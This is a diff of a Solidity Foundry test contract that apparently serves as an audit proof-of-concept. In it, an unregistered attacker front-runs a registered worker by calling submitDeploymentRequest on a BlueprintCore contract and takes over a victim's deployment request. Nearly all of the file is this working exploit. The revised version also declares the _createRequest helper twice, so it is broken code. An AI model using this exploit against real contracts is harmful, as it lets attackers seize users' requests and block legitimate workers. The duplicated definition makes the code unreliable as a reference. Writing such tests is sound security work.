@@ -1,59 +1,53 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
-
 import "./ExhibitHarness.sol";
 
 contract Exploit_149_L08_r1 is ExhibitHarness {
+    address internal constant WORKER = address(0xBEEF);
     address internal constant VICTIM = address(0xCAFE);
-    address internal constant WORKER = address(0x1234);
+    address internal constant ATTACKER = address(0xBAD);
+
+    function _createRequest(bytes32 pid) internal returns (bytes32 req) {
+        vm.prank(VICTIM);
+        req = blueprint.createProjectIDAndDeploymentRequest(pid, "base64Proposal", "https://server");
+    }
 
     function exploit() internal override {
         _impact("token_decimals", 18);
         _impact("cond_front_run", 1);
 
-        address attacker = vm.addr(0xB0B);
+        _attacker(ATTACKER);
+        _victim(VICTIM);
 
         // Legitimate worker registers a public key.
         vm.prank(WORKER);
         blueprint.setWorkerPublicKey(hex"1234");
 
-        // Before attack: a legitimate worker can claim an Issued request.
-        (bytes32 projectA, bytes32 requestA) = _createRequest(bytes32(uint256(1)), "proposalA");
-        bytes memory claimA = abi.encodeWithSelector(
-            BlueprintCore.submitDeploymentRequest.selector, projectA, requestA
+        // Before probe: victim creates request A, registered worker picks it up.
+        bytes32 reqA = _createRequest(bytes32(uint256(1)));
+        bytes memory dataA = abi.encodeWithSelector(
+            blueprint.submitDeploymentRequest.selector, bytes32(uint256(1)), reqA
         );
         vm.prank(WORKER);
-        bool okBefore = _probe("workerClaim", address(blueprint), claimA);
-        assertTrue(okBefore, "legitimate worker claim before attack failed");
+        bool okBefore = _probe("workerPickup", address(blueprint), dataA);
+        assertTrue(okBefore, "worker could not pick up before attack");
 
-        // Attack: unregistered attacker claims a fresh Issued request.
-        (bytes32 projectB, bytes32 requestB) = _createRequest(bytes32(uint256(2)), "proposalB");
-        bytes memory claimB = abi.encodeWithSelector(
-            BlueprintCore.submitDeploymentRequest.selector, projectB, requestB
+        // Attack: victim creates request B, unregistered attacker front-runs worker.
+        bytes32 reqB = _createRequest(bytes32(uint256(2)));
+        vm.prank(ATTACKER);
+        blueprint.submitDeploymentRequest(bytes32(uint256(2)), reqB);
+
+        // After probe: registered worker cannot pick up fresh request B.
+        bytes memory dataB = abi.encodeWithSelector(
+            blueprint.submitDeploymentRequest.selector, bytes32(uint256(2)), reqB
         );
-        vm.prank(attacker);
-        bool bypassed = _bypass("unregisteredWorkerClaimsRequest", address(blueprint), claimB);
-        assertTrue(bypassed, "unregistered attacker claim failed");
-
-        (BlueprintCore.Status status, address deployWorkerAddr) =
-            blueprint.requestDeploymentStatus(requestB);
-        assertEq(uint256(status), uint256(BlueprintCore.Status.Pickup), "request not Pickup");
-        assertEq(deployWorkerAddr, attacker, "attacker not assigned as worker");
-
-        // After attack: the legitimate worker cannot claim the same fresh request.
         vm.prank(WORKER);
-        bool okAfter = _probe("workerClaim", address(blueprint), claimB);
-        assertFalse(okAfter, "legitimate worker claim after attack should revert");
+        bool okAfter = _probe("workerPickup", address(blueprint), dataB);
+        assertFalse(okAfter, "registered worker should be blocked by unregistered attacker");
     }
 
-    function _createRequest(bytes32 projectId, string memory proposal)
-        private
-        returns (bytes32, bytes32 requestID)
-    {
+    function _createRequest(bytes32 pid) internal returns (bytes32 req) {
         vm.prank(VICTIM);
-        requestID = blueprint.createProjectIDAndDeploymentRequest(
-            projectId, proposal, "app.crestal.network"
-        );
-        return (projectId, requestID);
+        req = blueprint.createProjectIDAndDeploymentRequest(pid, "base64Proposal", "https://server");
     }
 }
